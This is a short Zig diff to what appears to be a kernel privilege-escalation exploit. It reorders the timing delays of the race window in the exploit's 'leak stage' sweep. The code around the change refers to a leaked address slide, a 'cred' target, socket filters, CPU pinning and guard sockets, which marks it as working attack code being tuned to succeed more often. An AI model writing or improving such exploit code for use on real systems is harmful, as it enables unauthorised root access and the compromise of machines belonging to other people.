@@ -116,6 +116,19 @@ fn stageDelay(base: u32, step: u32, stage: u32) u32 {
     return if (base > mag) base - mag else 1;
 }
 
+/// Leak-stage delay order: try shorter morph delays first because a gate
+/// miss with `inflight=false` means the old peer finished before Q sampled
+/// (the morph/Q start must move earlier), then cover the longer half.  For 8
+/// stages this covers the same set as `stageDelay` (base ± k*step).
+fn leakStageDelay(base: u32, step: u32, stage: u32) u32 {
+    if (step == 0 or stage == 0) return base;
+    if (stage <= 3) {
+        const mag = stage * step;
+        return if (base > mag) base - mag else 1;
+    }
+    return base + (stage - 3) * step;
+}
+
 fn runPhase(ph: Phase, cpus: [4]u32, filter: []const net.SockFilter, slide: u64, cred: u64) bool {
     const b = ph.bias;
     // Warm-up: arm + drain the guard sockets once, never shoots.
@@ -209,7 +222,7 @@ pub fn main() void {
     var stage: u32 = 0;
     while (stage < 8 and !got) : (stage += 1) {
         const r = stage % 4;
-        const ldelay = stageDelay(LEAK_DELAY, SWEEP_STEP, stage);
+        const ldelay = leakStageDelay(LEAK_DELAY, SWEEP_STEP, stage);
         log.print("[*] leak stage {d} delay={d}\n", .{ stage, ldelay });
         switch (leak.runLeakStage(stage, ldelay, filter, cpus[r], cpus[(r + 1) % 4], cpus[(r + 2) % 4], cpus[(r + 3) % 4], &slide)) {
             .ok => got = true,
